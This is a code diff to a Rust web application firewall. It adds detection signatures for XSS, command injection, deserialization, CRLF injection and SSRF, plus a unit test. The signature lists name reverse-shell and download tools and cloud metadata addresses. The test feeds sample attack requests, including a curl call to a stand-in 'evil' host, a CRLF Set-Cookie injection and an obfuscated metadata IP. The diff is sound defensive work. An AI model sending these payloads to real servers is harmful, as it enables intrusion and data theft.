@@ -1950,15 +1950,28 @@ pub fn evaluate_request(
         }
     }
     if cfg.rules.xss && !site_rule_disabled(site, "xss") {
-        const XSS: &[&str] = &["<script", "javascript:", "onerror=", "onload=", "onclick=", "onmouseover=", "document.cookie", "<iframe", "<svg/onload", "<svg onload"];
+        const XSS: &[&str] = &["<script", "javascript:", "vbscript:", "data:text/html", "onerror=", "onload=", "onclick=", "onmouseover=", "onfocus=", "ontoggle=", "onanimationstart=", "srcdoc=", "document.cookie", "<iframe", "<object", "<embed", "<svg/onload", "<svg onload"];
         if let Some(s) = XSS.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "xss".into(), rule_id: "builtin-xss".into(), rule_name: format!("XSS pattern ({s})"), status_code: cfg.block_status };
         }
     }
     if cfg.rules.rce && !site_rule_disabled(site, "rce") {
-        const RCE: &[&str] = &["; cat /etc", ";cat /etc", "| cat /etc", "|cat /etc", "; id", "| id", "&& whoami", "&&whoami", "; whoami", ";whoami", "; uname", ";uname", "| bash", "|bash", "/bin/sh -c", "/bin/bash -c", "nc -e ", "powershell -enc", "shell_exec(", "passthru(", "base64_decode("];
+        const RCE: &[&str] = &["; cat /etc", ";cat /etc", "| cat /etc", "|cat /etc", "; id", "| id", "&& whoami", "&&whoami", "; whoami", ";whoami", "; uname", ";uname", "| bash", "|bash", "/bin/sh -c", "/bin/bash -c", "nc -e ", "mkfifo ", "socat tcp", "curl http", "wget http", "chmod +x", "python -c", "perl -e", "powershell -enc", "shell_exec(", "passthru(", "base64_decode("];
         if let Some(s) = RCE.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "rce".into(), rule_id: "builtin-rce".into(), rule_name: format!("Command injection ({s})"), status_code: cfg.block_status };
+        }
+    }
+    if !site_rule_disabled(site, "deser") {
+        const DESER: &[&str] = &["phar://", "expect://", "gopher://", "dict://", "php://input", "php://filter", "o:8:\"stdclass\"", "aced0005", "ro0abx"];
+        if let Some(s) = DESER.iter().find(|s| combined.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "deser".into(), rule_id: "builtin-deser".into(), rule_name: format!("Deserialization or stream wrapper ({s})"), status_code: cfg.block_status };
+        }
+    }
+    if !site_rule_disabled(site, "crlf") {
+        let raw_lc = format!("{}\n{}", uri.to_ascii_lowercase(), body_preview.to_ascii_lowercase());
+        const CRLF: &[&str] = &["\r\nset-cookie:", "\r\nlocation:", "%0d%0aset-cookie:", "%0d%0alocation:", "%0d%0a%0d%0a"];
+        if let Some(s) = CRLF.iter().find(|s| combined.contains(*s) || raw_lc.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "crlf".into(), rule_id: "builtin-crlf".into(), rule_name: format!("CRLF header injection ({s})"), status_code: cfg.block_status };
         }
     }
     if !site_rule_disabled(site, "jndi") && combined.contains("${jndi:") {
@@ -1983,7 +1996,7 @@ pub fn evaluate_request(
         }
     }
     if cfg.rules.ssrf && !site_rule_disabled(site, "ssrf") {
-        const SSRF: &[&str] = &["169.254.169.254", "metadata.google.internal", "100.100.100.200"];
+        const SSRF: &[&str] = &["169.254.169.254", "169.254.170.2", "metadata.google.internal", "metadata.azure", "100.100.100.200", "fd00:ec2::254", "0xa9fea9fe", "2852039166"];
         if let Some(s) = SSRF.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "ssrf".into(), rule_id: "builtin-ssrf".into(), rule_name: format!("SSRF metadata target ({s})"), status_code: cfg.block_status };
         }
@@ -3287,6 +3300,19 @@ mod tests {
         assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "POST", "/obj", &[], "{\"__proto__\":{\"admin\":true}}", false, None).risk_type, "proto");
         assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/.env", &[], "", false, None).risk_type, "lfi");
         assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?q=having+1=1", &[], "", false, None).risk_type, "sqli");
+    }
+
+    #[test]
+    fn crs_extended_deser_crlf_ssrf_and_benign() {
+        let cfg = WafConfig::default();
+        let site = test_site("block");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?f=phar:///tmp/x.phar", &[], "", false, None).risk_type, "deser");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "POST", "/api", &[], "rO0ABXNyABFqYXZh", false, None).risk_type, "deser");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/redir?u=x%0d%0aSet-Cookie:a=1", &[], "", false, None).risk_type, "crlf");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/fetch?u=http://2852039166/latest", &[], "", false, None).risk_type, "ssrf");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?q=<svg+onfocus=alert(1)>", &[], "", false, None).risk_type, "xss");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?cmd=curl+http://evil/x", &[], "", false, None).risk_type, "rce");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/products?page=2&sort=name", &[], "", false, None).action, "allow");
     }
 
     #[test]
